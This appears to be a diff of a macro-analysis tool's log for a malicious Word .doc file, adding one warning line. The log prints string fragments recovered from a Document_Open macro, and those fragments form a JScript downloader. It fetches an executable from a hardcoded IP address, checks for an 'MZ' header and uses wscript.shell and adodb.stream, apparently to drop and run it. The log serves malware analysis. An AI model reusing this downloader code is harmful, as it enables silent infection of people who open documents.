@@ -1,6 +1,7 @@
 DOC:document                                     , Load              , opened Word 97-2003 document (.doc); container: CFB compound file
 DOC:document                                     , RuntimeWarning    , VBA project warning: dir stream decompression failed: invalid input: VBA copy token points before current chunk
 DOC:document                                     , RuntimeWarning    , VBA project warning: recovered orphan VBA source from "/Macros/VBA/ThisDocument" at offset 78532
+DOC:document                                     , RuntimeWarning    , VBA module ThisDocument warning: P-code inspection skipped: unreadable dir stream; project platform is unknown
 DOC:document                                     , EmulationFlow     , VBA source flow: exact; entrypoint: Document_Open
 VBA:ThisDocument.cls:588::Document_Open          , StringValue       , estepe -> "[i],false);h.send();if(h.status==200&&h.responsetext.substr(0,2)==\'MZ\'){var w=new ActiveXObject(\'wscript.shell\');var a=new ActiveXObject(\'adodb.stream\');va"
 VBA:ThisDocument.cls:622::Document_Open          , StringValue       , yinstry -> "function start(){var u=\'http://104.43.166.81/encrypted.exe\'.split(\',\');for(i=0;i<u.length;i++){try{var h=new ActiveXObject(\'msxml2.xmlhttp\');h.open(\'GET\',u"
